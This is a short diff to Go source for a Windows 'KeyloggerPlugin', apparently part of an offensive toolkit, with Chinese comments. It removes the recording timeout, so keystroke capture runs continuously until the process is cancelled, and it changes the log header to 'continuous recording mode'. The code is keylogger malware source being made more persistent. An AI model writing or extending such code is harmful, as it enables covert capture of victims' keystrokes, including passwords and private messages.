@@ -198,20 +198,11 @@ func keyboardHookProc(nCode int, wParam WPARAM, lParam LPARAM) LRESULT {
 func (p *KeyloggerPlugin) processEvents(ctx context.Context) error {
 	common.LogInfo("开始处理键盘事件...")
 	
-	// 超时定时器
-	timeout := time.NewTimer(p.duration)
-	defer timeout.Stop()
-	
 	// 完全模仿你的for ev := range evChan模式
 	for {
 		select {
 		case <-ctx.Done():
 			common.LogInfo("收到上下文取消信号，退出键盘记录")
-			stopHookChan <- true
-			return nil
-			
-		case <-timeout.C:
-			common.LogInfo("键盘记录时间到达，退出记录")
 			stopHookChan <- true
 			return nil
 			
@@ -243,7 +234,7 @@ func (p *KeyloggerPlugin) writeLogHeader() {
 	
 	// 模仿你的日志格式
 	fmt.Fprintf(logFile, "开始记录: %s\n", time.Now().Format("2006-01-02 15:04:05"))
-	fmt.Fprintf(logFile, "记录时长: %v\n", p.duration)
+	fmt.Fprintf(logFile, "记录模式: 持续记录\n")
 	fmt.Fprintf(logFile, "平台: Windows (高效版本)\n")
 	fmt.Fprintf(logFile, "================================\n\n")
 	logFile.Sync()
